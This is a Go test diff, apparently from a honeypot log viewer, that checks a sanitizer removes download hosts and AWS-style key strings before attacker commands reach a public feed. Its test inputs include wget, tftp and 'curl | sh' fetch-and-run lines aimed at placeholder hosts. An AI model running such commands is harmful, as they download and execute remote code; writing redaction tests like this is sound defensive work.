@@ -85,3 +85,15 @@ func TestReplayInfoViewBanned(t *testing.T) {
 		t.Fatalf("private replay info: %+v", r)
 	}
 }
+
+func TestSanitizeHidesDownloadHostsAndKeys(t *testing.T) {
+	for _, in := range []string{"wget evil.example/x.sh", "$ wget evil.example/x.sh", "router# tftp -g -r m evil.example", "echo AKIAABCDEFGHIJKLMNOP"} {
+		if got := sanitize(in); strings.Contains(got, "evil.example") || strings.Contains(got, "AKIA") {
+			t.Errorf("sanitize(%q) = %q", in, got)
+		}
+	}
+	ev := publicEvent(Event{IP: "198.51.100.7", Msg: "$ curl -s 203.0.113.9:8080/a | sh"})
+	if strings.Contains(ev.Msg, "203.0.") {
+		t.Errorf("public feed message keeps the download host: %q", ev.Msg)
+	}
+}
